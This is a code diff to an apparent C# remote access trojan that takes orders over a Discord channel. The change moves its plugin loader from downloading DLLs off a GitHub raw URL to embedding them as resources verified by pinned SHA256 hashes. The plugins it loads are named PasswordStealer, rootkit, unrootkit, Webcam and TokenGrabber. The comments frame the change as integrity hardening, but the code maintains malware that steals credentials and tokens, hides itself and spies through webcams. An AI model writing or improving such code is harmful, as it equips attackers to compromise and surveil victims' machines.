@@ -249,21 +249,23 @@ namespace Discord_rat
         public static Dictionary<string, Assembly> dll_holder = new Dictionary<string, Assembly>();
         public static Dictionary<string, object> activator_holder = new Dictionary<string, object>();
         /// <summary>
-        /// Plugin DLLs are served from this fork, not from upstream. A stranger's account can
-        /// be renamed, deleted or taken over; the payload would load whatever that URL returns.
+        /// Plugin assemblies are embedded in this payload. They are never fetched over the
+        /// network: the previous design pointed at a GitHub raw URL, which returned 404 the
+        /// moment the repository was renamed or made private, and the SHA256 guard could not
+        /// run because there were no bytes to hash.
         /// </summary>
-        private const string PluginBaseUrl = "https://raw.githubusercontent.com/uniqlovedb4/Discord-RAT-Reborn/master/Discord%20rat/Resources/";
-        public static Dictionary<string, string> dll_url_holder = new Dictionary<string, string> {
-            { "password", PluginBaseUrl + "PasswordStealer.dll" },
-            { "rootkit", PluginBaseUrl + "rootkit.dll" },
-            { "unrootkit", PluginBaseUrl + "unrootkit.dll" },
-            { "webcam", PluginBaseUrl + "Webcam.dll" },
-            { "token", PluginBaseUrl + "Token%20grabber.dll" }
+        public static Dictionary<string, string> dll_resource_holder = new Dictionary<string, string> {
+            { "password", "Plugin.PasswordStealer" },
+            { "rootkit", "Plugin.rootkit" },
+            { "unrootkit", "Plugin.unrootkit" },
+            { "webcam", "Plugin.Webcam" },
+            { "token", "Plugin.TokenGrabber" }
         };
         /// <summary>
-        /// SHA256 of each plugin as shipped in this repo. A download that does not match is
-        /// refused before it reaches <see cref="Assembly.Load(byte[])"/>: a compromised or
-        /// re-pointed URL then fails loudly instead of running attacker code in-process.
+        /// SHA256 of each embedded plugin. A resource that does not match is refused before
+        /// it reaches <see cref="Assembly.Load(byte[])"/>, so a build that was tampered with
+        /// after the fact fails loudly instead of running attacker code in-process.
+        /// Regenerate with <c>python scripts/update_hashes.py</c>.
         /// </summary>
         public static Dictionary<string, string> dll_hash_holder = new Dictionary<string, string> {
             { "password", "AE8ABF10E555CEE9769ABEA0E2D3379B11BC6A817F75A0B6038D294FA3D6A136" },
@@ -1250,26 +1252,10 @@ namespace Discord_rat
         /// first mismatch is reported to the channel and the plugin stays unloaded, so a
         /// tampered download degrades to a visible error instead of silent in-process code.
         /// </summary>
-        public static async Task LoadDll(string name, byte[] data)
-        {
-            string expected = dll_hash_holder.ContainsKey(name) ? dll_hash_holder[name] : null;
-            if (expected == null)
-            {
-                await Send_message(ChannelId, "refused plugin `" + name + "`: no hash pinned");
-                return;
-            }
-            string actual = Sha256Hex(data);
-            if (!string.Equals(expected, actual, StringComparison.OrdinalIgnoreCase))
-            {
-                await Send_message(ChannelId, "refused plugin `" + name + "`: hash mismatch, expected " + expected.Substring(0, 16) + ".. got " + actual.Substring(0, 16) + "..");
-                return;
-            }
-            dll_holder[name] = Assembly.Load(data);
-        }
         /// <summary>
-        /// Downloads and pins a plugin once. Returns false when the download failed or the
-        /// hash did not match, so callers answer with a message instead of throwing a
-        /// KeyNotFoundException on the missing type.
+        /// Reads one embedded plugin, verifies its SHA256 and loads it. Returns false when the
+        /// resource is missing from the build or the digest does not match, so callers answer
+        /// with a message instead of throwing a KeyNotFoundException on the missing type.
         /// </summary>
         public static async Task<bool> EnsurePlugin(string name)
         {
@@ -1277,18 +1263,52 @@ namespace Discord_rat
             {
                 return true;
             }
-            byte[] data;
-            try
+            string resource;
+            if (!dll_resource_holder.TryGetValue(name, out resource))
             {
-                data = await LinkToBytes(dll_url_holder[name]);
-            }
-            catch (Exception error)
-            {
-                await Send_message(ChannelId, "plugin `" + name + "` download failed: " + error.Message);
+                await Send_message(ChannelId, "unknown plugin `" + name + "`");
                 return false;
             }
-            await LoadDll(name, data);
-            return dll_holder.ContainsKey(name);
+            byte[] data;
+            using (Stream stream = typeof(Program).Assembly.GetManifestResourceStream(resource))
+            {
+                if (stream == null)
+                {
+                    await Send_message(ChannelId, "plugin `" + name + "` is not embedded in this build");
+                    return false;
+                }
+                using (MemoryStream buffer = new MemoryStream())
+                {
+                    stream.CopyTo(buffer);
+                    data = buffer.ToArray();
+                }
+            }
+            if (!await VerifyPlugin(name, data))
+            {
+                return false;
+            }
+            dll_holder[name] = Assembly.Load(data);
+            return true;
+        }
+        /// <summary>
+        /// Compares the embedded bytes against the pinned digest and reports expected vs actual
+        /// on a mismatch so a re-vendored plugin with a stale hash is diagnosable from the channel.
+        /// </summary>
+        public static async Task<bool> VerifyPlugin(string name, byte[] data)
+        {
+            string expected;
+            if (!dll_hash_holder.TryGetValue(name, out expected) || string.IsNullOrEmpty(expected))
+            {
+                await Send_message(ChannelId, "refused plugin `" + name + "`: no hash pinned");
+                return false;
+            }
+            string actual = Sha256Hex(data);
+            if (!string.Equals(expected, actual, StringComparison.OrdinalIgnoreCase))
+            {
+                await Send_message(ChannelId, "refused plugin `" + name + "`: hash mismatch, expected `" + expected.ToLowerInvariant() + "` got `" + actual + "`");
+                return false;
+            }
+            return true;
         }
         /// <summary>Lowercase hex SHA256 of a byte array.</summary>
         public static string Sha256Hex(byte[] data)
